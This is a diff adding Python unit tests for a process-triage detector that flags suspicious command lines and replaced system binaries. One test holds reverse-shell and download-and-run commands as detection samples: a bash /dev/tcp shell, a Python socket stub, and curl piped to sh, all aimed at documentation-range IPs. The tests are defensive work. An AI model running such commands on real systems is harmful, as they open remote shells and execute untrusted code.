@@ -9,12 +9,13 @@ from __future__ import annotations
 import sys
 import unittest
 from pathlib import Path
+from types import SimpleNamespace
 
 REPO_ROOT = Path(__file__).parent.parent
 sys.path.insert(0, str(REPO_ROOT / "agent_controller"))
 
 from schemas import ProcessInfo, Snapshot, SignatureStatus  # noqa: E402
-from triage import build_digest  # noqa: E402
+from triage import _is_updated_system_binary, build_digest  # noqa: E402
 
 
 def _proc(
@@ -46,6 +47,44 @@ def _config(patterns: list[str] | None = None, trusted_path_substrings: list[str
 
 
 class TriageExclusionTest(unittest.TestCase):
+    def test_trusted_interpreter_running_a_reverse_shell_is_not_excluded(self):
+        for command in (
+            "bash -c 'bash -i >& /dev/tcp/198.51.100.7/9001 0>&1'",
+            "python3 -c import socket,os;s=socket.socket();os.dup2(s.fileno(),0)",
+            "sh -c curl -s http://203.0.113.9/x | sh",
+        ):
+            with self.subTest(command=command):
+                digest = build_digest(
+                    _snapshot([_proc(900, "x", "/usr/bin/x", "TrustedOther", command_line=command)]), _config()
+                )
+                self.assertEqual(len(digest.suspicious_processes), 1)
+                # 文字列の一致だけなので、自動実行の根拠にはしない。
+                self.assertIn(900, digest.weak_evidence_pids)
+
+    def test_ordinary_developer_commands_stay_excluded(self):
+        for command in ("bash -c git log | shuf | head", "nc -l 8000", "curl -s http://localhost/ | jq .",
+                        "python3 -c import socket;print(socket.socket())"):
+            with self.subTest(command=command):
+                digest = build_digest(
+                    _snapshot([_proc(900, "x", "/usr/bin/x", "TrustedOther", command_line=command)]), _config()
+                )
+                self.assertEqual(digest.suspicious_processes, [])
+
+    def test_binary_replaced_by_a_package_update_is_recognised(self):
+        def stat(uid=0, mode=0o100755):
+            return lambda path: SimpleNamespace(st_uid=uid, st_mode=mode)
+
+        def missing(path):
+            raise FileNotFoundError(path)
+
+        updated = _proc(1, "chrome", "/opt/google/chrome/chrome (deleted)", "Unsigned")
+        self.assertTrue(_is_updated_system_binary(updated, stat()))
+        self.assertFalse(_is_updated_system_binary(updated, stat(uid=1000)))
+        self.assertFalse(_is_updated_system_binary(updated, stat(mode=0o100777)))
+        self.assertFalse(_is_updated_system_binary(updated, missing))
+        for path in ("/tmp/x (deleted)", "/home/u/x (deleted)", "/usr/bin/../../tmp/x (deleted)", "/usr/bin/x"):
+            self.assertFalse(_is_updated_system_binary(_proc(1, "x", path, "Unsigned"), stat()), path)
+
     def test_windows_trusted_microsoft_system32_is_excluded(self):
         snapshot = _snapshot([
             _proc(500, "services.exe", r"C:\Windows\System32\services.exe", "TrustedMicrosoft"),
